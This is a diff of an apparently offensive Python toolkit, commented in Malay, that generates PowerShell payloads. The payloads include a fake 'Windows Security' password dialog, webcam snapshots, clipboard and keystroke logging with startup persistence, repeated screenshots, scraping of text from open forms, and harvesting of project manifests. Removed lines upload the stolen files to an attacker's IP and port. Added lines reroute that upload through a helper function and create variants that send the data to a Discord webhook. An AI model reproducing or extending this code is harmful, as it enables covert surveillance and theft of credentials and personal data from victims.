-    ps(AJ+";$f=New-Object Windows.Forms.Form;$f.Text='Windows Security';$f.Size='380,200';"
+    ps(AJ+UD+";$f=New-Object Windows.Forms.Form;$f.Text='Windows Security';$f.Size=New-Object Drawing.Size 380,200;"
        "$f.StartPosition='CenterScreen';$f.TopMost=$true;"
        "$l=New-Object Windows.Forms.Label;$l.Text='Masukkan kata laluan untuk teruskan';$l.SetBounds(20,10,330,25);$f.Controls.Add($l);"
        "$p=New-Object Windows.Forms.TextBox;$p.UseSystemPasswordChar=$true;$p.SetBounds(20,45,320,30);$f.Controls.Add($p);"
        "$b=New-Object Windows.Forms.Button;$b.Text='OK';$b.SetBounds(255,90,85,28);$f.Controls.Add($b);"
        "$b.Add_Click({$s=$env:TEMP+'\\p.txt';$p.Text|Out-File $s -Encoding utf8;"
-       "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$s)|Out-Null;$f.Close()});"
+       "UD $s;$f.Close()});"
        "$f.AcceptButton=$b;[void]$f.ShowDialog()"))
 
 add(C, "fake_login_loop", "Kotak kredensial palsu berulang 3 kali",
@@ -775,10 +798,10 @@ add(C, "rename_desktop_files", "Kacau nama fail Desktop (kecil)",
        "%{Rename-Item $_.FullName ($_.BaseName+' (1)'+$_.Extension) -EA 0}"))
 
 add(C, "open_webcam_shots", "5 gambar webcam via ffmpeg (kalau ada)",
-    ps("$o=$env:TEMP+'\\wc';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
+    ps(UD+"$o=$env:TEMP+'\\wc';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
        "ffmpeg -f dshow -i video=\"default\" -frames:v 5 -y ($o+'\\c%d.jpg') 2>$null;"
        "if(Test-Path ($o+'\\c1.jpg')){Compress-Archive -Path ($o+'\\*') -DestinationPath ($env:TEMP+'\\wc.zip') -Force;"
-       "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$env:TEMP+'\\wc.zip')|Out-Null}"))
+       "UD $env:TEMP+'\\wc.zip'}"))
 
 # =============================================================== 11 KEYSLOG
 C = "11_Input"
@@ -832,42 +855,42 @@ add(C, "keylogger_autostart", "Keylogger + startup persist + exfil 60s",
        "Start-Process powershell '-w','hidden','-nop','-ep','bypass','-File',$sc"))
 
 add(C, "clipboard_logger", "Log clipboard berubah selama 10 minit",
-    ps(AJ+";$o=$env:TEMP+'\\cb.txt';$l='';$n=0;"
-       "while($n -lt 120){$c=[Windows.Forms.Clipboard]::GetText() -EA 0;"
+    ps(AJ+UD+";$o=$env:TEMP+'\\cb.txt';$l='';$n=0;"
+       "while($n -lt 120){$c=try{[Windows.Forms.Clipboard]::GetText()}catch{$null};"
        "if($c -and $c -ne $l){$l=$c;('--- '+$c)|Out-File $o -Append -Encoding utf8};"
        "Start-Sleep 5;$n++};"
-       "if(Test-Path $o){$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$o)|Out-Null}",
+       "if(Test-Path $o){UD $o}",
        ), "10 minit = 120 kitaran 5s. Tambah/mengurang ikut keperluan.")
 
 add(C, "clipboard_once", "Exfil clipboard semasa sahaja",
-    ps(AJ+";$c=[Windows.Forms.Clipboard]::GetText();"
+    ps(AJ+UD+";$c=[Windows.Forms.Clipboard]::GetText();"
        "$c|Out-File $env:TEMP\\cb.txt -Encoding utf8;"
-       "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$env:TEMP+'\\cb.txt')|Out-Null"))
+       "UD $env:TEMP+'\\cb.txt'"))
 
 add(C, "screenshot_on_click", "Screenshot setiap kali klik (30 tangkapan)",
-    ps(AJ+";$o=$env:TEMP+'\\cl';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
+    ps(AJ+UD+";$o=$env:TEMP+'\\cl';if(Test-Path $o){rm $o -Recurse -Force};mkdir $o|Out-Null;"
        "for($i=1;$i -le 30;$i++){$b=[Windows.Forms.Screen]::PrimaryScreen.Bounds;"
        "$bmp=New-Object Drawing.Bitmap $b.Width,$b.Height;"
        "$g=[Drawing.Graphics]::FromImage($bmp);$g.CopyFromScreen(0,0,0,0,$b.Size);"
        "$bmp.Save($o+'\\'+$i+'.jpg');$bmp.Dispose();Start-Sleep 10};"
        "Compress-Archive -Path ($o+'\\*') -DestinationPath ($env:TEMP+'\\cl.zip') -Force;"
-       "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$env:TEMP+'\\cl.zip')|Out-Null"))
+       "UD $env:TEMP+'\\cl.zip'"))
 
 add(C, "active_window_list", "Senarai tetingkap aktif sekarang (konteks)",
-    ps("(Get-Process|Where MainWindowTitle|Select ProcessName,MainWindowTitle|"
+    ps(UD+"(Get-Process|Where MainWindowTitle|Select ProcessName,MainWindowTitle|"
        "Out-File $env:TEMP\\w.txt -Encoding utf8);"
-       "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$env:TEMP+'\\w.txt')|Out-Null"))
+       "UD $env:TEMP+'\\w.txt'"))
 
 add(C, "form_autofill_grab", "Tangkap teks borang terbuka (UIAutomation)",
-    ps("Add-Type -AssemblyName UIAutomationClient;"
+    ps(UD+"Add-Type -AssemblyName UIAutomationClient;"
        "$r=[System.Windows.Automation.AutomationElement]::RootElement;"
        "$c=New-Object System.Windows.Automation.PropertyCondition "
-       "([System.Windows.Automation.AutomationElement]::ControlTypeProperty),"
-       "[System.Windows.Automation.ControlType]::Edit;"
+       "([System.Windows.Automation.AutomationElement]::ControlTypeProperty,"
+       "[System.Windows.Automation.ControlType]::Edit);"
        "$r.FindAll([System.Windows.Automation.TreeScope]::Descendants,$c)|"
        "%{$_.GetCurrentPattern([System.Windows.Automation.ValuePattern]::Pattern).Current.Value}|"
        "Out-File $env:TEMP\\f.txt -Encoding utf8;"
-       "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$env:TEMP+'\\f.txt')|Out-Null"))
+       "UD $env:TEMP+'\\f.txt'"))
 
 # =============================================================== 12 BONUS
 C = "12_Bonus"
@@ -920,11 +943,20 @@ add(C, "cleanup_self", "Padam artefak + jejak selepas jalan",
        "Where LastWriteTime -gt (Get-Date).AddMinutes(-10)|Remove-Item -Force -EA 0"))
 
 add(C, "upload_manifests_only", "Exfil manifest projek (tak muat turun besar)",
-    ps("Get-ChildItem $env:USERPROFILE -Recurse -Depth 4 -Force -Include package.json,pom.xml,"
+    ps(UD+"Get-ChildItem $env:USERPROFILE -Recurse -Depth 4 -Force -Include package.json,pom.xml,"
        "build.gradle,requirements.txt,*.csproj -EA 0|Select -First 40|"
        "%{'### '+$_.FullName;Get-Content $_.FullName -TotalCount 20}|"
        "Out-File $env:TEMP\\mn.txt -Encoding utf8;"
-       "$w=New-Object Net.WebClient;$w.UploadFile('http://"+IP+":"+PORT+"/up','POST',$env:TEMP+'\\mn.txt')|Out-Null"))
+       "UD $env:TEMP+'\\mn.txt'"))
+
+# ---------------------------------------------- varian hantar ke Discord
+for _c, _n, _d, _b, _nt in list(P):
+    if _b and "UD $" in _b and not _n.endswith("_discord"):
+        _nb = _b.replace("s='" + SINK + "'", "s='discord'")
+        if _nb != _b:
+            P.append((_c, _n + "_discord", _d + " [DISCORD SIPHON]",
+                      _nb, "Hantar ke webhook Discord, bukan server"))
+
 
 # ------------------------------------------------------------------ tulis
 def main():
